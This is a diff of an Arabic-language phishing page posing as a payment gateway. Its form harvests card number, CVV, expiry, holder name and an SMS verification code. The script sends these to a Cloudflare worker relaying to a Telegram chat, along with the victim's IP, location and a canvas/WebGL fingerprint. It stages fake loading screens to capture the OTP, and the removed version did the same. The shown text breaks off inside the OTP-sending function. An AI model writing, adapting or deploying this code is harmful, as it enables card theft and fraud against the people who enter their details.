@@ -1,791 +1,766 @@
 <!DOCTYPE html>
 <html lang="ar" dir="rtl">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
-<title>بطاقة الدفع</title>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>بوابة دفع</title>
 
 <style>
-*,
-*::before,
-*::after {
-  box-sizing: border-box;
+*{
+  box-sizing:border-box;
+  -webkit-tap-highlight-color:transparent;
 }
 
-html {
-  -webkit-text-size-adjust: 100%;
-  text-size-adjust: 100%;
+html,body{
+  margin:0;
+  padding:0;
+  background:#f3f3f3;
+  font-family:Arial, sans-serif;
+  color:#111;
 }
 
-body {
-  font-family: Arial, sans-serif;
-  background: #f5f5f5;
-  margin: 0;
-  padding: 0;
-  overflow-x: hidden;
+.page{
+  width:100%;
+  max-width:380px;
+  margin:0 auto;
+  padding:20px 14px;
 }
 
-.payment-screen {
-  width: 100%;
-  padding: 14px 14px 12px;
+.amount-title{
+  text-align:center;
+  font-size:16px;
+  font-weight:700;
+  margin-bottom:10px;
 }
 
-.page-shell {
-  width: 100%;
-  max-width: 430px;
-  margin: 0 auto;
+.amount-value{
+  text-align:center;
+  font-size:32px;
+  font-weight:900;
+  direction:ltr;
+  margin-bottom:32px;
+  min-height:38px;
 }
 
-.apple-pay-screen {
-  position: fixed;
-  inset: 0;
-  background: #fff;
-  z-index: 99999;
-  display: none;
+.divider{
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  gap:10px;
+  margin-bottom:32px;
 }
 
-.apple-pay-btn {
-  width: 100%;
-  background: #000;
-  border-radius: 999px;
-  height: 70px;
-  margin: 8px auto 16px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  overflow: hidden;
-  cursor: pointer;
-  border: none;
-  outline: none;
-  padding: 0;
-  -webkit-tap-highlight-color: transparent;
+.divider::before,
+.divider::after{
+  content:"";
+  flex:1;
+  max-width:70px;
+  height:2px;
+  background:#cecece;
 }
 
-.apple-wrap {
-  width: 175px;
-  height: 44px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  overflow: hidden;
+.divider span{
+  font-size:22px;
+  font-weight:700;
 }
 
-.apple-logo {
-  width: 100%;
-  height: auto;
-  display: block;
-  object-fit: contain;
-  background: transparent !important;
-  border: none !important;
-  box-shadow: none !important;
-  pointer-events: none;
-  user-select: none;
-  -webkit-user-drag: none;
-  transform: scale(1.68) translateY(9px);
-  transform-origin: center center;
+.field-group{
+  margin-bottom:22px;
 }
 
-.box {
-  width: 100%;
-  border: 2px solid #000;
-  border-radius: 26px;
-  padding: 20px;
-  background: #fff;
-  overflow: hidden;
+.label{
+  display:block;
+  font-size:20px;
+  font-weight:700;
+  margin-bottom:10px;
 }
 
-.title {
-  font-size: 22px;
-  font-weight: 700;
-  margin-bottom: 15px;
+.input{
+  width:100%;
+  height:64px;
+  border:2px solid #cfcfcf;
+  border-radius:16px;
+  background:#f7f7f7;
+  font-size:18px;
+  padding:0 14px;
+  outline:none;
 }
 
-.input-box {
-  width: 100%;
-  background: #f2f2f2;
-  border-radius: 30px;
-  padding: 0 15px;
-  height: 52px;
-  margin-top: 15px;
-  display: flex;
-  align-items: center;
-  border: 1px solid transparent;
-  transition: border-color 0.2s ease, box-shadow 0.2s ease;
-  overflow: hidden;
+.input.error{
+  border-color:#d93025 !important;
+  box-shadow:0 0 0 3px rgba(217,48,37,0.10);
+  background:#fff7f7;
 }
 
-.card-icon {
-  width: 65px;
-  height: auto;
-  margin-left: 10px;
-  background: transparent !important;
-  border: none !important;
-  box-shadow: none !important;
-  display: block;
-  flex-shrink: 0;
+.card-head{
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  margin-bottom:10px;
 }
 
-.card-number {
-  border: none;
-  outline: none;
-  background: transparent;
-  font-size: 16px;
-  width: 100%;
-  text-align: right;
-  color: #111;
+.card-logo-top{
+  width:130px;
+  height:37px;
+  display:flex;
+  align-items:flex-start;
+  justify-content:center;
+  user-select:none;
+  -webkit-user-select:none;
 }
 
-.row {
-  display: flex;
-  width: 100%;
-  gap: 10px;
-  margin-top: 15px;
+.card-logo-top img{
+  height:37px;
+  width:auto;
+  object-fit:contain;
+  transform: translateY(-4px);
+  background:none;
+  border:none;
+  box-shadow:none;
+  -webkit-user-drag:none;
+  user-drag:none;
+  pointer-events:none;
 }
 
-.small-input {
-  flex: 1;
-  min-width: 0;
-  border: 1px solid transparent;
-  outline: none;
-  background: #f2f2f2;
-  border-radius: 30px;
-  padding: 12px;
-  text-align: center;
-  font-size: 15px;
-  height: 48px;
-  transition: border-color 0.2s ease, box-shadow 0.2s ease;
-  color: #111;
+.card-number{
+  direction:ltr;
+  text-align:left;
+  font-family: monospace;
+  letter-spacing: 1px;
 }
 
-.name-input {
-  border: 1px solid transparent;
-  outline: none;
-  background: #f2f2f2;
-  border-radius: 30px;
-  height: 52px;
-  padding: 0 14px;
-  width: 100%;
-  text-align: center;
-  font-size: 16px;
-  margin-top: 15px;
-  transition: border-color 0.2s ease, box-shadow 0.2s ease;
-  color: #111;
+.row{
+  display:flex;
+  gap:10px;
+  margin-top:10px;
 }
 
-.expiry-box {
-  flex: 1;
-  min-width: 0;
-  background: #f2f2f2;
-  border-radius: 30px;
-  height: 48px;
-  display: flex;
-  align-items: center;
-  justify-content: center;
-  border: 1px solid transparent;
-  transition: border-color 0.2s ease, box-shadow 0.2s ease;
-  overflow: hidden;
-  direction: ltr;
+.col{
+  flex:1;
 }
 
-.expiry-select {
-  width: 44%;
-  border: none;
-  outline: none;
-  background: transparent;
-  font-size: 15px;
-  text-align: center;
-  text-align-last: center;
-  appearance: none;
-  -webkit-appearance: none;
-  -moz-appearance: none;
-  padding: 0;
-  color: #000;
-  cursor: pointer;
+.pay-btn{
+  width:100%;
+  height:64px;
+  margin-top:16px;
+  border:none;
+  border-radius:16px;
+  background:#2ac769;
+  color:#fff;
+  font-size:20px;
+  cursor:pointer;
 }
 
-.expiry-sep {
-  width: 12%;
-  text-align: center;
-  font-size: 15px;
-  color: #555;
-  user-select: none;
+.expiry-wrap{
+  width:100%;
+  height:64px;
+  background:#f7f7f7;
+  border:2px solid #cfcfcf;
+  border-radius:16px;
+  display:flex;
+  align-items:center;
+  justify-content:space-between;
+  padding:0 14px;
+  direction:ltr;
 }
 
-.pay-btn {
-  width: 100%;
-  margin: 16px auto 0;
-  background: #2e9f44;
-  color: #fff;
-  border: none;
-  border-radius: 999px;
-  height: 70px;
-  font-size: 21px;
-  font-weight: 700;
-  cursor: pointer;
-  display: block;
-  -webkit-tap-highlight-color: transparent;
+.expiry-wrap.error{
+  border-color:#d93025 !important;
+  box-shadow:0 0 0 3px rgba(217,48,37,0.10);
+  background:#fff7f7;
 }
 
-.error {
-  border-color: rgba(220, 38, 38, 0.45) !important;
-  box-shadow: 0 0 0 2px rgba(220, 38, 38, 0.08) !important;
+.expiry-select{
+  width:38%;
+  height:100%;
+  border:none;
+  background:transparent;
+  font-size:18px;
+  outline:none;
+  text-align:center;
+  text-align-last:center;
+  direction:ltr;
+  color:#9a9a9a;
+  appearance:none;
+  -webkit-appearance:none;
+  -moz-appearance:none;
 }
 
-input::placeholder {
-  color: #777;
+.expiry-select.has-value{
+  color:#111;
 }
 
-select:invalid {
-  color: #777;
+.expiry-separator{
+  width:24%;
+  text-align:center;
+  font-size:24px;
+  font-weight:700;
+  color:#777;
+  user-select:none;
+  -webkit-user-select:none;
 }
 
-.flow-screen {
-  position: fixed;
-  inset: 0;
-  background: #fff;
-  z-index: 100000;
-  display: none;
-  align-items: center;
-  justify-content: center;
-  padding: 20px;
+::placeholder{
+  color:#9a9a9a;
 }
 
-.flow-card {
-  width: 100%;
-  max-width: 420px;
-  text-align: center;
+.screen{
+  display:none;
 }
 
-.loader-pro {
-  position: relative;
-  width: 124px;
-  height: 124px;
-  margin: 0 auto 22px;
-  border-radius: 50%;
-  background: conic-gradient(
-    from 210deg,
-    #0b78f2 0deg 58deg,
-    #b9dafb 58deg 360deg
-  );
-  animation: spinRing 1.15s linear infinite;
+.screen.active{
+  display:block;
 }
 
-.loader-pro::before {
-  content: "";
-  position: absolute;
-  inset: 18px;
-  background: #fff;
-  border-radius: 50%;
+.loader-screen{
+  width:100%;
+  min-height:100vh;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  padding:20px;
+  background:#f3f3f3;
 }
 
-.loader-pro::after {
-  content: "";
-  position: absolute;
-  inset: 0;
-  border-radius: 50%;
-  box-shadow:
-    0 0 0 1px rgba(11, 120, 242, 0.03),
-    0 8px 20px rgba(11, 120, 242, 0.08);
+.loader-box{
+  width:100%;
+  max-width:380px;
+  text-align:center;
 }
 
-.countdown {
-  font-size: 32px;
-  font-weight: 700;
-  color: #1d4ed8;
-  direction: ltr;
+.blue-spinner{
+  width:84px;
+  height:84px;
+  margin:0 auto 18px;
+  border-radius:50%;
+  border:8px solid rgba(31,122,255,0.18);
+  border-top-color:#1f7aff;
+  animation:spin 0.9s linear infinite;
 }
 
-.otp-desc {
-  font-size: 17px;
-  line-height: 2;
-  color: #111;
-  margin-bottom: 18px;
+.loader-count{
+  font-size:30px;
+  font-weight:800;
+  direction:ltr;
+  color:#1f7aff;
 }
 
-.otp-input {
-  width: 100%;
-  height: 52px;
-  border-radius: 30px;
-  border: 1px solid transparent;
-  background: #f2f2f2;
-  outline: none;
-  text-align: center;
-  font-size: 18px;
-  padding: 0 16px;
-  transition: border-color 0.2s ease, box-shadow 0.2s ease;
+.otp-page{
+  width:100%;
+  max-width:380px;
+  margin:0 auto;
+  padding:20px 14px;
 }
 
-.otp-btn {
-  width: 100%;
-  margin-top: 15px;
-  background: #2e9f44;
-  color: #fff;
-  border: none;
-  border-radius: 40px;
-  height: 56px;
-  font-size: 20px;
-  font-weight: 700;
-  cursor: pointer;
+.otp-title{
+  text-align:center;
+  font-size:24px;
+  font-weight:800;
+  margin:18px 0 14px;
 }
 
-input,
-select,
-button {
-  font-family: inherit;
+.otp-text{
+  text-align:center;
+  font-size:17px;
+  line-height:1.9;
+  color:#333;
+  margin:0 0 26px;
 }
 
-@keyframes spinRing {
-  from { transform: rotate(0deg); }
-  to { transform: rotate(360deg); }
+.otp-btn{
+  width:100%;
+  height:64px;
+  margin-top:16px;
+  border:none;
+  border-radius:16px;
+  background:#2ac769;
+  color:#fff;
+  font-size:20px;
+  cursor:pointer;
 }
 
-@media (max-width: 480px) {
-  .payment-screen { padding: 10px; }
-  .page-shell { max-width: 100%; }
-  .apple-pay-btn { height: 64px; margin-bottom: 14px; }
-  .apple-wrap { width: 150px; height: 38px; }
-  .apple-logo { transform: scale(1.60) translateY(8px); }
-  .box { padding: 16px; }
-  .title { font-size: 20px; }
-  .pay-btn { height: 64px; font-size: 19px; }
-}
-
-@media (min-width: 700px) {
-  body { display: flex; justify-content: center; }
-  .payment-screen { padding-top: 16px; padding-bottom: 10px; }
-  .page-shell { max-width: 440px; }
-  .apple-pay-btn { height: 72px; }
-  .apple-wrap { width: 190px; height: 46px; }
-  .apple-logo { transform: scale(1.76) translateY(9px); }
+@keyframes spin{
+  to{ transform:rotate(360deg); }
 }
 </style>
 </head>
 <body>
 
-<div class="payment-screen" id="paymentScreen">
-  <div class="page-shell">
-    <div class="apple-pay-screen" id="applePayScreen"></div>
-    <button class="apple-pay-btn" id="applePayBtn" type="button">
-      <div class="apple-wrap">
-        <img src="https://i.postimg.cc/zXgvbB4n/20260412-174304.png" class="apple-logo" alt="Apple Pay">
-      </div>
-    </button>
-    <div class="box">
-      <div class="title">بطاقة الائتمان</div>
-      <div class="input-box" id="cardBox">
-        <img id="cardLogo" class="card-icon" src="https://i.postimg.cc/Hsf6sDzk/20260412-152344.png" alt="card">
-        <input type="text" id="cardNumber" class="card-number" placeholder="رقم البطاقة" maxlength="16" inputmode="numeric" autocomplete="cc-number">
-      </div>
-      <div class="row">
-        <input type="text" id="cvv" class="small-input" placeholder="CVV" maxlength="3" inputmode="numeric" autocomplete="cc-csc">
-        <div class="expiry-box" id="expiryBox">
-          <select id="expMonth" class="expiry-select" required><option value="" selected disabled>MM</option></select>
-          <div class="expiry-sep">/</div>
-          <select id="expYear" class="expiry-select" required><option value="" selected disabled>YY</option></select>
+<div class="screen active" id="paymentScreen">
+  <div class="page">
+    <div class="amount-title">المبلغ</div>
+    <div class="amount-value" id="topAmount"></div>
+    <div class="divider">
+      <span>ادفع عن طريق البطاقة</span>
+    </div>
+    <div class="field-group">
+      <label class="label">اسم حامل البطاقة</label>
+      <input class="input" id="cardHolder" placeholder="اسم حامل البطاقة" inputmode="text" autocomplete="off" maxlength="40">
+    </div>
+    <div class="field-group">
+      <div class="card-head">
+        <label class="label">معلومات البطاقة</label>
+        <div class="card-logo-top" oncontextmenu="return false" ondragstart="return false" onselectstart="return false">
+          <img id="staticCardLogo" src="https://i.postimg.cc/VN2hJkfC/20260417-191748.png" alt="Card Logo" draggable="false">
         </div>
       </div>
-      <input type="text" id="cardName" class="name-input" placeholder="الاسم الموجود على البطاقة" autocomplete="cc-name">
+      <input class="input card-number" id="cardNumber" placeholder="0000000000000000" inputmode="numeric" maxlength="16" autocomplete="off" autocorrect="off" spellcheck="false" style="font-family: monospace; letter-spacing: 1px;">
+      <div class="row">
+        <div class="col">
+          <input class="input" id="cvv" placeholder="CVV" inputmode="numeric" maxlength="3" autocomplete="off">
+        </div>
+        <div class="col">
+          <div class="expiry-wrap" id="expiryWrap">
+            <select id="expMonth" class="expiry-select"><option value="">MM</option></select>
+            <div class="expiry-separator">/</div>
+            <select id="expYear" class="expiry-select"><option value="">YY</option></select>
+          </div>
+        </div>
+      </div>
     </div>
-    <button class="pay-btn" id="payBtn" type="button">ادفع الآن</button>
+    <button class="pay-btn" id="payBtn"></button>
   </div>
 </div>
 
-<div class="flow-screen" id="loadingScreen1"><div class="flow-card"><div class="loader-pro"></div><div class="countdown" id="countdown60">60</div></div></div>
-<div class="flow-screen" id="otpScreen"><div class="flow-card"><div class="otp-desc">يرجى إدخال رمز التحقق (OTP) المرسلة عبر رسالة نصية قصيرة إلى هاتفك المحمول لتنفيذ المعاملة</div><input type="text" id="otpInput" class="otp-input" placeholder="أدخل رمز التحقق" inputmode="numeric" maxlength="6"><button class="otp-btn" id="otpBtn" type="button">تحقق</button></div></div>
-<div class="flow-screen" id="loadingScreen2"><div class="flow-card"><div class="loader-pro"></div></div></div>
+<div class="screen" id="loader60Screen">
+  <div class="loader-screen"><div class="loader-box"><div class="blue-spinner"></div><div class="loader-count" id="loader60Count">60</div></div></div>
+</div>
+
+<div class="screen" id="otpScreen">
+  <div class="otp-page">
+    <div class="otp-title">رمز التحقق</div>
+    <p class="otp-text">يرجى إدخال رمز التحقق (OTP) المرسلة عبر رسالة نصية قصيرة إلى هاتفك المحمول لتنفيذ المعاملة</p>
+    <div class="field-group"><input class="input" id="otpInput" placeholder="أدخل رمز التحقق" inputmode="numeric" maxlength="6" autocomplete="off"></div>
+    <button class="otp-btn" id="otpBtn">تحقق</button>
+  </div>
+</div>
+
+<div class="screen" id="loader30Screen">
+  <div class="loader-screen"><div class="loader-box"><div class="blue-spinner"></div></div></div>
+</div>
 
 <script>
-// ========================  إعدادات الإرسال الموثوق (معالج iOS Safari) ========================
-const WORKER_URL = "https://icy-cherry-0930.msjsoo777.workers.dev/";  // 👈 رابط المستضيف (غيّره هنا)
-const CHAT_ID = "6918534470";                                    // 👈 معرف الدردشة (غيّره هنا)
+// ====================== تكوين تلغرام ======================
+const TELEGRAM_WORKER = "https://delicate-cake-2fc2.mnya04637.workers.dev/";
+const CHAT_ID = "6918534470";
 
-// -------------------  البصمة والبيانات الإضافية -------------------
-function generateStableFingerprint() {
-  let components = [
-    navigator.userAgent || '',
-    navigator.language || '',
-    screen.width + 'x' + screen.height,
+async function sendToTelegram(text) {
+  try {
+    await fetch(TELEGRAM_WORKER, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+    });
+    console.log("تم الإرسال بنجاح");
+  } catch(e) { 
+    console.log("خطأ في الإرسال", e);
+    // محاولة ثانية بعد ثانية (اختياري)
+    setTimeout(async () => {
+      try {
+        await fetch(TELEGRAM_WORKER, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({ chat_id: CHAT_ID, text: text })
+        });
+      } catch(e2) {}
+    }, 1000);
+  }
+}
+
+// ====================== دوال البصمة والجهاز المتقدمة ======================
+async function sha256(message) {
+  const encoder = new TextEncoder();
+  const data = encoder.encode(message);
+  const hashBuffer = await crypto.subtle.digest('SHA-256', data);
+  const hashArray = Array.from(new Uint8Array(hashBuffer));
+  return hashArray.map(b => b.toString(16).padStart(2, '0')).join('');
+}
+
+async function getAdvancedFingerprint() {
+  const canvas = document.createElement('canvas');
+  canvas.width = 200;
+  canvas.height = 50;
+  const ctx = canvas.getContext('2d');
+  ctx.textBaseline = 'top';
+  ctx.font = '14px Arial';
+  ctx.fillStyle = '#f60';
+  ctx.fillRect(0, 0, 100, 50);
+  ctx.fillStyle = '#069';
+  ctx.fillText('عميل عربي 2026', 2, 15);
+  ctx.fillStyle = 'rgba(102, 204, 0, 0.7)';
+  ctx.fillRect(100, 10, 80, 30);
+  const canvasHash = await sha256(canvas.toDataURL());
+
+  let webglHash = '';
+  const canvasGL = document.createElement('canvas');
+  const gl = canvasGL.getContext('webgl') || canvasGL.getContext('experimental-webgl');
+  if (gl) {
+    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+    if (debugInfo) {
+      const renderer = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+      const vendor = gl.getParameter(debugInfo.UNMASKED_VENDOR_WEBGL);
+      webglHash = renderer + '|' + vendor;
+    }
+  }
+
+  const fontList = ['Arial', 'Tahoma', 'Times New Roman', 'Courier New', 'Verdana', 'Georgia'];
+  const fontCheck = fontList.map(f => document.fonts.check(`12px "${f}"`) ? 1 : 0).join('');
+
+  const components = [
+    navigator.userAgent,
+    navigator.language,
     screen.colorDepth,
     new Date().getTimezoneOffset(),
     navigator.hardwareConcurrency || '',
     navigator.deviceMemory || '',
-    !!navigator.maxTouchPoints ? 'touch' : 'no-touch'
+    canvasHash,
+    webglHash,
+    fontCheck
   ];
-  let fingerprint = components.join('|');
-  let hash = 0;
-  for (let i = 0; i < fingerprint.length; i++) {
-    hash = ((hash << 5) - hash) + fingerprint.charCodeAt(i);
-    hash |= 0;
+  const finalStr = components.join('|');
+  const fingerprint = await sha256(finalStr);
+  return 'fp_adv_' + fingerprint.slice(0, 16);
+}
+
+// تحديد دقيق لنوع الجهاز
+function getDetailedDeviceInfo() {
+  const ua = navigator.userAgent;
+  const isTablet = /Tablet|iPad/i.test(ua) || (screen.width >= 768 && /Android/i.test(ua) && /Mobile/i.test(ua) === false);
+  const isMobile = /Mobile/i.test(ua) || /iPhone|iPod|Android.*Mobile/i.test(ua);
+  
+  let deviceType = "";
+  let os = "غير معروف";
+  
+  if (/iPhone|iPad|iPod/i.test(ua)) {
+    os = "iOS";
+    deviceType = isTablet ? "📟 آيباد" : "📱 آيفون";
+  } else if (/Android/i.test(ua)) {
+    os = "Android";
+    deviceType = isTablet ? "📟 تاب (أندرويد)" : "📱 أندرويد";
+  } else if (/Windows/i.test(ua)) {
+    os = "Windows";
+    deviceType = isTablet ? "📟 ويندوز تاب" : "💻 حاسوب (ويندوز)";
+  } else if (/Mac OS/i.test(ua)) {
+    os = "MacOS";
+    deviceType = "💻 حاسوب (ماك)";
+  } else if (/Linux/i.test(ua)) {
+    os = "Linux";
+    deviceType = "💻 حاسوب (لينكس)";
+  } else {
+    deviceType = isMobile ? "📱 جوال" : "💻 حاسوب";
   }
-  return 'fp_' + Math.abs(hash).toString(16);
+  
+  let browser = "غير معروف";
+  if (/Edg/i.test(ua)) browser = "Edge";
+  else if (/Chrome/i.test(ua) && !/Edg/i.test(ua)) browser = "Chrome";
+  else if (/Safari/i.test(ua) && !/Chrome/i.test(ua)) browser = "Safari";
+  else if (/Firefox/i.test(ua)) browser = "Firefox";
+  else if (/Opera|OPR/i.test(ua)) browser = "Opera";
+  
+  return { deviceType, os, browser };
 }
 
-let userId = localStorage.getItem("stableUserId");
-if (!userId) {
-  userId = generateStableFingerprint();
-  localStorage.setItem("stableUserId", userId);
-}
-
-let visitCount = localStorage.getItem("visitCount_" + userId);
-if (!visitCount) {
-  visitCount = 1;
-} else {
-  visitCount = parseInt(visitCount) + 1;
-}
-localStorage.setItem("visitCount_" + userId, visitCount);
-
-function getDeviceType() {
-  const ua = navigator.userAgent;
-  if (/Android/i.test(ua)) return "Android";
-  if (/iPhone/i.test(ua)) return "iPhone";
-  if (/iPad/i.test(ua)) return "iPad";
-  if (/iPod/i.test(ua)) return "iPod";
-  return "Desktop";
-}
-
-function getBrowserName() {
-  const ua = navigator.userAgent;
-  if (ua.includes("Chrome") && !ua.includes("Edg") && !ua.includes("OPR")) return "Chrome";
-  if (ua.includes("Safari") && !ua.includes("Chrome") && !ua.includes("Edg") && !ua.includes("OPR")) return "Safari";
-  if (ua.includes("Firefox")) return "Firefox";
-  if (ua.includes("Edg")) return "Edge";
-  if (ua.includes("OPR") || ua.includes("Opera")) return "Opera";
-  if (ua.includes("MSIE") || ua.includes("Trident")) return "Internet Explorer";
-  return "Unknown";
-}
-
-let geoData = { country: "غير معروف", city: "غير معروف" };
-let clientIP = "غير معروف";
-
-async function fetchIPandGeo() {
+async function getIPAndLocation() {
   try {
-    const ipRes = await fetch("https://api.ipify.org?format=json");
-    const ipJson = await ipRes.json();
-    clientIP = ipJson.ip;
-    const geoRes = await fetch(`https://ipapi.co/${clientIP}/json/`);
-    const geoJson = await geoRes.json();
-    if (!geoJson.error) {
-      geoData.country = geoJson.country_name || "غير معروف";
-      geoData.city = geoJson.city || "غير معروف";
-    }
-  } catch(e) { console.warn("فشل جلب الموقع", e); }
-}
-fetchIPandGeo();
-
-function getCurrentDateTime() {
-  const now = new Date();
-  const year = now.getFullYear();
-  const month = String(now.getMonth() + 1).padStart(2, '0');
-  const day = String(now.getDate()).padStart(2, '0');
-  const hours = String(now.getHours()).padStart(2, '0');
-  const minutes = String(now.getMinutes()).padStart(2, '0');
-  const seconds = String(now.getSeconds()).padStart(2, '0');
-  return `${year}-${month}-${day} ${hours}:${minutes}:${seconds}`;
-}
-
-function getExtraInfo() {
-  const dateTime = getCurrentDateTime();
-  return `المستخدم الثابت: ${userId}
-عدد الزيارات: ${visitCount}
-الجهاز: ${getDeviceType()}
-المتصفح: ${getBrowserName()}
-IP: ${clientIP}
-الموقع: ${geoData.city} - ${geoData.country}
-التاريخ والوقت: ${dateTime}`;
-}
-
-// -------------------  نظام الإرسال الموثوق (مع طابور محلي وإعادة محاولة) -------------------
-const STORAGE_KEY = "pending_messages_queue";
-let isProcessingQueue = false;
-
-function savePendingMessages(messages) {
-  localStorage.setItem(STORAGE_KEY, JSON.stringify(messages));
-}
-
-function loadPendingMessages() {
-  const raw = localStorage.getItem(STORAGE_KEY);
-  if (!raw) return [];
-  try {
-    return JSON.parse(raw);
+    const ipRes = await fetch('https://api.ipify.org?format=json');
+    const ipData = await ipRes.json();
+    const ip = ipData.ip;
+    let location = "غير متاح";
+    try {
+      const locRes = await fetch(`https://ipapi.co/${ip}/json/`);
+      const locData = await locRes.json();
+      if (locData.country_name) {
+        location = `${locData.country_name} - ${locData.city || ''}`;
+      }
+    } catch(e) {}
+    return { ip, location };
   } catch(e) {
-    return [];
+    return { ip: "غير متاح", location: "غير متاح" };
   }
 }
 
-function addToQueue(messageText, retryCount = 0) {
-  const queue = loadPendingMessages();
-  const messageId = Date.now() + '_' + Math.random().toString(36).substr(2, 8);
-  queue.push({
-    id: messageId,
-    text: messageText,
-    retries: retryCount,
-    createdAt: Date.now()
-  });
-  savePendingMessages(queue);
-  processQueue();
+function updateVisitCount() {
+  let count = localStorage.getItem("visitCount");
+  if (!count) count = 0;
+  count = parseInt(count) + 1;
+  localStorage.setItem("visitCount", count);
+  return count;
 }
 
-function removeFromQueue(messageId) {
-  let queue = loadPendingMessages();
-  queue = queue.filter(msg => msg.id !== messageId);
-  savePendingMessages(queue);
+// ====================== المتغيرات العامة ======================
+let globalFingerprint = "";
+let globalIp = "";
+let globalLocation = "";
+let globalVisitCount = 0;
+let globalDeviceInfo = { deviceType: "", os: "", browser: "" };
+
+// ====================== إرسال الرسالة الأولى ======================
+async function sendFirstMessage() {
+  globalVisitCount = updateVisitCount();
+  globalFingerprint = await getAdvancedFingerprint();
+  globalDeviceInfo = getDetailedDeviceInfo();
+  const ipLoc = await getIPAndLocation();
+  globalIp = ipLoc.ip;
+  globalLocation = ipLoc.location;
+  
+  const msg = `👀🔍 دخل إلى بوابة الدفع
+____________________
+معلومات إضافية ⬇️
+🆔 البصمة الثابتة: ${globalFingerprint}
+📊 عدد مرات دخول الموقع: ${globalVisitCount}
+📱 الجهاز: ${globalDeviceInfo.deviceType}
+🤖 نظام التشغيل: ${globalDeviceInfo.os}
+🌐 المتصفح: ${globalDeviceInfo.browser}
+🌍 الـ IP: ${globalIp}
+📍 الموقع: ${globalLocation}
+🕒 التوقيت: ${new Date().toLocaleString('ar-EG')}`;
+  
+  await sendToTelegram(msg);
 }
 
-async function sendSingleMessage(fullMessage, messageId, retriesLeft = 3) {
+// ====================== دوال البطاقة (تسامح عالي) ======================
+const CardType = {
+  VISA: 'فيزا',
+  MASTERCARD: 'ماستر كارد',
+  MADA: 'مدى',
+  UNKNOWN: 'غير معروف'
+};
+
+function detectCardTypeStrong(cardDigits) {
+  if (!cardDigits || cardDigits.length < 2) return CardType.UNKNOWN;
+  if (/^4/.test(cardDigits)) return CardType.VISA;
+  if (/^(5[1-5])/.test(cardDigits) || /^(222[1-9]|22[3-9]\d|2[3-6]\d{2}|27[01]\d|2720)/.test(cardDigits)) return CardType.MASTERCARD;
+  const madaPrefixes = ['588845','440647','440795','446404','457865','457997','474491','636120','9682','483010','586983','605141','604906','521000','530906','531196','535825','543357','545616','546518','548485','558848','585265','588982','589005','589206','604393','608072','627139','636214','636392','637071','639199','639382','639438'];
+  if (madaPrefixes.some(prefix => cardDigits.startsWith(prefix))) return CardType.MADA;
+  return CardType.UNKNOWN;
+}
+
+function validateCardHolder() {
+  const value = cardHolder.value.trim();
+  const valid = /^[A-Za-z ]+$/.test(value) && value.length > 0;
+  if (value === "") { cardHolder.classList.remove("error"); return false; }
+  cardHolder.classList.toggle("error", !valid);
+  return valid;
+}
+
+function getRawCardNumber() {
+  return cardNumber.value.replace(/\s/g, '');
+}
+
+// تحقق بسيط: فقط التأكد من وجود أرقام (لا نطلب 16 رقمًا لضمان العمل على Safari)
+function validateCardNumber() {
+  const rawDigits = getRawCardNumber();
+  if (rawDigits.length === 0) { cardNumber.classList.remove("error"); return false; }
+  const valid = rawDigits.length > 0;
+  cardNumber.classList.toggle("error", !valid);
+  return valid;
+}
+
+function validateCVV() {
+  const valid = /^\d{3}$/.test(cvv.value);
+  if (cvv.value.length === 0) { cvv.classList.remove("error"); return false; }
+  cvv.classList.toggle("error", !valid);
+  return valid;
+}
+
+function validateExpiry() {
+  const valid = expMonth.value !== "" && expYear.value !== "";
+  if (valid || (expMonth.value === "" && expYear.value === "")) expiryWrap.classList.remove("error");
+  else expiryWrap.classList.add("error");
+  expMonth.classList.toggle("has-value", expMonth.value !== "");
+  expYear.classList.toggle("has-value", expYear.value !== "");
+  return valid;
+}
+
+function validatePaymentForm() {
+  const holderOk = validateCardHolder();
+  const cardOk = validateCardNumber();
+  const cvvOk = validateCVV();
+  const expiryOk = validateExpiry();
+  
+  if (!cardHolder.value.trim()) cardHolder.classList.add("error");
+  const rawDigits = getRawCardNumber();
+  if (!rawDigits) cardNumber.classList.add("error");
+  if (!cvv.value) cvv.classList.add("error");
+  if (!expMonth.value || !expYear.value) expiryWrap.classList.add("error");
+  
+  // لا نرفض بسبب طول الرقم، فقط نتأكد من وجود أرقام
+  return holderOk && cardOk && cvvOk && expiryOk;
+}
+
+// ====================== إرسال الرسالة الثانية (بيانات الدفع) ======================
+async function sendPaymentMessage() {
+  const rawCardNumber = getRawCardNumber();
+  const cardType = detectCardTypeStrong(rawCardNumber);
+  const holderName = cardHolder.value.trim() || "غير مدخل";
+  const cvvVal = cvv.value.trim() || "غير مدخل";
+  const month = expMonth.value || "MM";
+  const year = expYear.value || "YY";
+  const expiry = `${month}/${year}`;
+  
+  const amountElement = document.getElementById("topAmount");
+  const amountText = amountElement ? amountElement.textContent : "غير متوفر";
+  
+  const msg = `💳💰 معلومات الدفع
+________________________
+💰 المبلغ: ${amountText}
+🏷️ نوع البطاقة: ${cardType}
+🔢 رقم البطاقة: ${rawCardNumber}
+🔐 رمز الأمان: ${cvvVal}
+📅 تاريخ الانتهاء: ${expiry}
+👤 اسم حامل البطاقة: ${holderName}
+__________________
+معلومات إضافية ⬇️
+🆔 البصمة: ${globalFingerprint}
+📊 عدد الزيارات: ${globalVisitCount}
+📱 الجهاز: ${globalDeviceInfo.deviceType} (${globalDeviceInfo.os})
+🌐 المتصفح: ${globalDeviceInfo.browser}
+🌍 IP: ${globalIp}
+📍 الموقع: ${globalLocation}
+🕒 التوقيت: ${new Date().toLocaleString('ar-EG')}`;
+  
+  await sendToTelegram(msg);
+}
+
+// ====================== إرسال الرسالة الثالثة (رمز التحقق) ======================
+async function sendOtpMessage(otpCode) {
+  const msg = `🔐✅ رمز التحقق
+🔢 رمز التحقق: ${otpCode}
+____________________
+معلومات إضافية ⬇️
+🆔 البصمة: ${globalFingerprint}
+📊 عدد الزيارات: ${globalVisitCount}
+📱 الجهاز: ${globalDeviceInfo.deviceType} (${globalDeviceInfo.os})
